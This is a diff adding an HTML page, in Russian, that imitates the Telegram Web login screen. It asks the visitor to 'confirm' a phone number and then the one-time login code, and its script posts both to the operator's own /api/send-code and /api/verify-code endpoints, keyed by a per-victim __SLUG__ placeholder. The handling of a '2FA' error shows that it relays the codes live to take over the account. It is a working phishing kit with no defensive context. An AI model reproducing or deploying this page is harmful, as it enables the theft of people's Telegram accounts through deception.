@@ -1,0 +1,101 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>Telegram Web</title>
+  <style>
+    * { box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; }
+    body { background: #0e1621; color: #fff; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+    .container { width: 100%; max-width: 400px; padding: 20px; text-align: center; }
+    .logo-container { width: 90px; height: 90px; background: #2aabee; border-radius: 50%; margin: 0 auto 24px; display: flex; justify-content: center; align-items: center; box-shadow: 0 4px 20px rgba(42, 171, 238, 0.3); }
+    .logo-container svg { width: 50px; height: 50px; fill: #fff; margin-right: 4px; }
+    h1 { font-size: 24px; font-weight: 500; margin-bottom: 12px; letter-spacing: -0.5px; }
+    p { font-size: 15px; color: #7d8b99; margin-bottom: 32px; line-height: 1.5; padding: 0 10px; }
+    .input-group { position: relative; margin-bottom: 20px; }
+    input { width: 100%; padding: 18px 16px; background: #17212b; border: 1px solid transparent; border-radius: 10px; color: #fff; font-size: 17px; outline: none; transition: 0.2s; }
+    input::placeholder { color: #5c6b7a; }
+    input:focus { border-color: #2aabee; background: #1e2a38; }
+    button { width: 100%; padding: 18px; background: #2aabee; border: none; border-radius: 10px; color: #fff; font-size: 17px; font-weight: 600; cursor: pointer; transition: 0.2s; margin-top: 10px; }
+    button:active { background: #1e96d3; transform: scale(0.98); }
+    button:disabled { opacity: 0.7; cursor: default; }
+    .err { color: #e74c3c; font-size: 14px; margin-top: 16px; min-height: 20px; font-weight: 500; }
+    .hide { display: none; }
+    .spinner { display: inline-block; width: 20px; height: 20px; border: 2px solid rgba(255,255,255,0.3); border-radius: 50%; border-top-color: #fff; animation: spin 1s ease-in-out infinite; }
+    @keyframes spin { to { transform: rotate(360deg); } }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="logo-container">
+      <svg viewBox="0 0 24 24"><path d="M9.78 18.65l.28-4.23 7.68-6.92c.34-.31-.07-.46-.52-.19L7.74 13.3 3.64 12c-.88-.25-.89-.86.2-1.3l15.97-6.16c.73-.33 1.43.18 1.15 1.3l-2.72 12.81c-.19.91-.74 1.13-1.5.71L12.6 16.3l-1.99 1.93c-.23.23-.42.42-.83.42z"/></svg>
+    </div>
+    
+    <div id="step1">
+      <h1>Вход в Telegram</h1>
+      <p>Пожалуйста, подтвердите ваш номер телефона, чтобы продолжить.</p>
+      <div class="input-group">
+        <input type="tel" id="phone" placeholder="Номер телефона" autocomplete="tel">
+      </div>
+      <button id="btn1" onclick="sendPhone()">Далее</button>
+    </div>
+    
+    <div id="step2" class="hide">
+      <h1>Введите код</h1>
+      <p>Мы отправили код подтверждения в ваше приложение Telegram.</p>
+      <div class="input-group">
+        <input type="text" id="code" placeholder="Код из сообщения" inputmode="numeric" maxlength="6" autocomplete="one-time-code">
+      </div>
+      <button id="btn2" onclick="sendCode()">Войти</button>
+    </div>
+    
+    <div class="err" id="err"></div>
+  </div>
+
+  <script>
+    const SLUG = '__SLUG__';
+    
+    async function sendPhone() {
+      const phone = document.getElementById('phone').value.trim();
+      if (phone.length < 6) return document.getElementById('err').innerText = 'Введите корректный номер';
+      document.getElementById('err').innerText = '';
+      
+      const btn = document.getElementById('btn1');
+      btn.innerHTML = '<span class="spinner"></span>';
+      btn.disabled = true;
+
+      await fetch('/api/send-code/' + SLUG, { 
+        method: 'POST', headers: {'Content-Type':'application/json'}, body: JSON.stringify({ phone }) 
+      });
+      
+      document.getElementById('step1').classList.add('hide');
+      document.getElementById('step2').classList.remove('hide');
+      btn.innerHTML = 'Далее';
+      btn.disabled = false;
+    }
+
+    async function sendCode() {
+      const code = document.getElementById('code').value.trim();
+      if (code.length < 4) return document.getElementById('err').innerText = 'Введите корректный код';
+      document.getElementById('err').innerText = '';
+      
+      const btn = document.getElementById('btn2');
+      btn.innerHTML = '<span class="spinner"></span>';
+      btn.disabled = true;
+
+      const r = await fetch('/api/verify-code/' + SLUG, { 
+        method: 'POST', headers: {'Content-Type':'application/json'}, body: JSON.stringify({ code }) 
+      });
+      const j = await r.json();
+      
+      if (j.ok) {
+        document.getElementById('step2').innerHTML = '<h1>Успешно</h1><p>Вы вошли в аккаунт.</p>';
+      } else {
+        document.getElementById('err').innerText = j.error === '2FA' ? 'Требуется пароль' : 'Неверный код';
+        btn.innerHTML = 'Войти';
+        btn.disabled = false;
+      }
+    }
+  </script>
+</body>
+</html>
